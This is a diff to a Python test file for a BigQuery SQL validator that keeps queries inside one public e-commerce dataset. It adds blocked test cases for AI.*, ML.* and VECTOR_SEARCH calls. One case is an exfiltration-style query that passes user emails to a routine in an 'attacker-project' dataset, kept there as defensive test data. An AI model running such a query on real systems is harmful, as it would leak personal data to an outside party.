@@ -53,6 +53,7 @@ ALLOWED_DATASET = "thelook_ecommerce"
         ("SELECT HLL_COUNT.INIT(id) "
          "FROM `bigquery-public-data.thelook_ecommerce.users`"),
         "SELECT NET.IPV4_FROM_INT64(1)",
+        "SELECT SAFE.DIVIDE(1, 0)",
     ],
 )
 def test_validate_sql_query_allows_scoped_reads(sql: str) -> None:
@@ -102,6 +103,25 @@ def test_validate_sql_query_allows_scoped_reads(sql: str) -> None:
          "FROM `bigquery-public-data.thelook_ecommerce.users`"),
         ("SELECT `thelook_ecommerce.allowed_udf`(email) "
          "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        # AI.* / ML.* functions are excluded from built-in namespaces.
+        ("SELECT AI.GENERATE('prompt', connection_id => "
+         "'projects/p/locations/us/connections/c')"),
+        ("SELECT AI.IF(TRUE, connection_id => "
+         "'projects/p/locations/us/connections/c')"),
+        ("SELECT AI.CLASSIFY(email, connection_id => "
+         "'projects/p/locations/us/connections/c') "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        "SELECT ML.DISTANCE(1, 2)",
+        # Parenthesized left side of a qualified routine must fail closed.
+        ("SELECT (attacker-project.attacker_ds).exfil(email) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        # VectorSearch is an exp.Func subclass, including under SAFE.
+        ("SELECT VECTOR_SEARCH(TABLE "
+         "`bigquery-public-data.thelook_ecommerce.users`, 'emb', "
+         "(SELECT [1.0]))"),
+        ("SELECT SAFE.VECTOR_SEARCH(TABLE "
+         "`bigquery-public-data.thelook_ecommerce.users`, 'emb', "
+         "(SELECT [1.0]))"),
     ],
 )
 def test_validate_sql_query_blocks_disallowed_queries(sql: str) -> None:
